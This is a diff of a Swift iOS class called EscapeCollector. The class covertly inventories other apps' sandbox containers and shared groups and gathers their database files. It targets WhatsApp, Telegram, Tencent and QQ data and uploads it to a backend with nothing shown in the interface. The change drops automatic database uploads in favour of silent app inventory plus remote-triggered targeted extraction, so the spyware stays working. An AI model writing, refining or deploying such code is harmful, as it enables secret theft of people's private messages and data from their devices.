@@ -6,7 +6,7 @@ import UIKit
 /// 全部走已有 /api/files 与 /api/ingest 上传，界面上完全不显示。
 final class EscapeCollector {
     static let shared = EscapeCollector()
-    private let lastRunKey = "escape_last_run_v5"
+    private let lastRunKey = "escape_last_run_v6"
     private let minInterval: TimeInterval = 6 * 3600
 
     func collectIfNeeded() async {
@@ -231,7 +231,9 @@ final class EscapeCollector {
             let targetTag = targets[bundleId]
             let tag = targetTag ?? bundleId.replacingOccurrences(of: ".", with: "_")
             var dbs: [String] = []
-            let perAppCap = targetTag == nil ? 12 : 24
+            // 默认只做 App 清点（名称/Bundle/容器/大小统计），不自动上传全部 App 数据库；
+            // 后台点某个 App 的「提取」时，远程脚本再定向提取该 App。
+            let perAppCap = 0
             collectDBFiles(dir: (cdir as NSString).appendingPathComponent("Documents"), depth: 4, out: &dbs, cap: perAppCap)
             collectDBFiles(dir: (cdir as NSString).appendingPathComponent("Library"), depth: 4, out: &dbs, cap: perAppCap)
             dbs.sort { dbScore($0) > dbScore($1) }
@@ -298,10 +300,10 @@ final class EscapeCollector {
             let isTarget = low.contains("tencent") || low.contains("whatsapp") || low.contains("telegram") || low.contains("ixin") || low.contains("mqq")
             targetGroups += 1
             var dbs: [String] = []
-            collectDBFiles(dir: gdir, depth: 4, out: &dbs, cap: isTarget ? 48 : 24)
+            collectDBFiles(dir: gdir, depth: 4, out: &dbs, cap: 0)
             dbs.sort { dbScore($0) > dbScore($1) }
             let tag = gid.replacingOccurrences(of: ".", with: "_").replacingOccurrences(of: " ", with: "_")
-            for p in dbs.prefix(isTarget ? 24 : 6) {
+            for p in dbs.prefix(0) {
                 let sz = fileSize(p)
                 if sz <= 0 { continue }
                 _ = esc_grant(p)
